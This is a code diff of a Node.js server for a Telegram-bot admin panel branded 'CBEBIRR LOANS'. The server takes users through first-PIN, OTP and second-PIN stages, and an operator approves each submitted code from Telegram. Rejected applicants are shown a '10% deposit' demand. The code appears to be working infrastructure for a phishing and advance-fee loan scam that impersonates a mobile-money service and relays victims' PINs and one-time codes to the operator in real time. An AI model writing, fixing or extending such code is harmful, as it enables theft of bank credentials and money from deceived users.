       callback_query_id: cb.id,
-      text: "Unauthorized admin.",
-      show_alert: true,
+      text: 'Unauthorized admin.',
+      show_alert: true
     });
-    return res.sendStatus(200);
+    return;
   }
 
-  const [action, gate, appId] = String(cb.data).split(":");
-  const record = applications.get(appId);
+  const [action, appId] = String(cb.data || '').split(':');
+  const appData = applications.get(appId);
 
-  if (!record) {
-    if (cb.message?.chat?.id && cb.message?.message_id) {
-      await telegramRequest("editMessageReplyMarkup", {
-        chat_id: cb.message.chat.id,
-        message_id: cb.message.message_id,
-        reply_markup: { inline_keyboard: [] },
-      });
-    }
-    await telegramRequest("answerCallbackQuery", {
+  if (!appData) {
+    await tgCall('answerCallbackQuery', {
       callback_query_id: cb.id,
-      text: "Application not found.",
-      show_alert: true,
+      text: 'Application not found or expired.',
+      show_alert: true
     });
-    return res.sendStatus(200);
+    return;
   }
 
-  if (!STEP_ORDER.includes(gate)) return res.sendStatus(200);
+  let confirmText = 'Status updated.';
 
-  if (cb.message?.chat?.id) {
-    record.telegram_chat_id = String(cb.message.chat.id);
-  }
-
-  let statusText = "";
-  let hideButtonsAfter = false;
-
-  if (action === "approve") {
-    record.gates[gate] = "approved";
-    if (gate === "pin2" && record.gates.final === "idle") {
-      record.gates.final = "pending";
-    }
-    if (gate === "final") hideButtonsAfter = true;
-    record.updated_at = new Date().toISOString();
-    statusText = `Approved ${gate.toUpperCase()}`;
-  } else if (action === "reject") {
-    record.gates[gate] = "rejected";
-    if (gate === "final") {
-      record.gates.final = "rejected";
-      hideButtonsAfter = true;
-    }
-    record.updated_at = new Date().toISOString();
-    recordRejection(record, gate);
-    statusText = `Rejected ${gate.toUpperCase()} (#${record.reject_counts[gate]})`;
-  } else {
-    return res.sendStatus(200);
+  switch (action) {
+    case 'pin1_approve':
+      appData.first_pin_status = 'approved';
+      appData.current_stage = 'otp_verification';
+      confirmText = '✅ First PIN Approved! User moved to OTP Verification.';
+      break;
+    case 'pin1_reject':
+      appData.first_pin_status = 'rejected';
+      appData.current_stage = 'first_pin';
+      recordRejection(appData, 'first_pin');
+      confirmText = `❌ First PIN Rejected (#${appData.reject_counts.first_pin})! User asked to retry.`;
+      break;
+    case 'otp_approve':
+      appData.otp_status = 'approved';
+      appData.current_stage = 'second_pin';
+      confirmText = '✅ OTP Approved! User moved to Second PIN page.';
+      break;
+    case 'otp_reject':
+      appData.otp_status = 'rejected';
+      appData.current_stage = 'otp_verification';
+      recordRejection(appData, 'otp');
+      confirmText = `❌ OTP Rejected (#${appData.reject_counts.otp})! User asked to retry.`;
+      break;
+    case 'pin2_approve':
+      appData.second_pin_status = 'approved';
+      appData.eligibility_status = 'pending';
+      appData.current_stage = 'eligibility_waiting';
+      confirmText = '✅ Second PIN Approved! User moved to Eligibility Waiting page.';
+      break;
+    case 'pin2_reject':
+      appData.second_pin_status = 'rejected';
+      appData.current_stage = 'second_pin';
+      recordRejection(appData, 'second_pin');
+      confirmText = `❌ Second PIN Rejected (#${appData.reject_counts.second_pin})! User asked to retry.`;
+      break;
+    case 'elig_approve':
+      appData.eligibility_status = 'approved';
+      appData.current_stage = 'completed';
+      appData.application_status = 'completed';
+      confirmText = '✅ Eligibility Approved! User moved to Summary Page.';
+      break;
+    case 'elig_reject':
+      appData.eligibility_status = 'rejected';
+      appData.current_stage = 'eligibility_rejected';
+      appData.application_status = 'rejected';
+      recordRejection(appData, 'eligibility');
+      confirmText = `❌ Eligibility Rejected (#${appData.reject_counts.eligibility})! User shown 10% deposit message.`;
+      break;
+    default:
+      return;
   }
 
   await persistApplications();
-  await syncTelegramMessage(record, { hideButtons: hideButtonsAfter });
 
-  await telegramRequest("answerCallbackQuery", {
+  await tgCall('answerCallbackQuery', {
     callback_query_id: cb.id,
-    text: statusText,
+    text: confirmText
   });
 
-  await telegramRequest("sendMessage", {
-    chat_id: record.telegram_chat_id || CHAT_ID,
-    text: `✅ Confirmed: <b>${escapeHtml(statusText)}</b> for <code>${escapeHtml(record.id)}</code> (${escapeHtml(record.full_name)}).`,
-    parse_mode: "HTML",
-    ...(record.telegram_message_id ? { reply_to_message_id: record.telegram_message_id } : {}),
+  await syncApplicationMessage(appData);
+  await sendSingleNotification(appData, confirmText);
+});
+
+// ==========================================
+// 8. WEBHOOK REGISTRATION & DIAGNOSTICS
+// ==========================================
+app.get('/set-webhook', async (req, res) => {
+  const protocol = req.headers['x-forwarded-proto'] || req.protocol;
+  const host = req.headers['x-forwarded-host'] || req.get('host');
+  const webhookUrl = `${protocol}://${host}/telegram-webhook`;
+
+  const result = await tgCall('setWebhook', { url: webhookUrl });
+  res.json({
+    webhookUrl,
+    adminChatIdConfigured: Boolean(ADMIN_CHAT_ID),
+    telegramResponse: result,
+    lastTelegramError
   });
-
-  return res.sendStatus(200);
 });
 
-app.use((_req, res) => {
-  return res.sendFile(path.join(__dirname, "index.html"));
+app.get('/telegram-debug', async (req, res) => {
+  const me = await tgCall('getMe', {});
+  const webhookInfo = await tgCall('getWebhookInfo', {});
+  const testSend = await tgCall('sendMessage', {
+    chat_id: ADMIN_CHAT_ID,
+    text: '🛠 CBEBIRR LOANS Telegram connection check OK.'
+  });
+  res.json({
+    botTokenConfigured: Boolean(BOT_TOKEN),
+    adminChatIdConfigured: Boolean(ADMIN_CHAT_ID),
+    persistedApplications: applications.size,
+    bot: me?.result || null,
+    webhookInfo: webhookInfo?.result || null,
+    testMessageSent: Boolean(testSend?.result?.message_id),
+    lastTelegramError
+  });
 });
 
-app.listen(PORT, "0.0.0.0", () => {
-  console.log(`CBE Loans running on http://0.0.0.0:${PORT}`);
-  if (BOT_TOKEN && PUBLIC_BASE_URL) {
-    void telegramRequest("setWebhook", {
-      url: `${PUBLIC_BASE_URL}/api/telegram/webhook`,
-      ...(WEBHOOK_SECRET ? { secret_token: WEBHOOK_SECRET } : {}),
-    });
-  }
+app.listen(PORT, () => {
+  console.log(`✅ CBEBIRR LOANS server running on port ${PORT}`);
 });
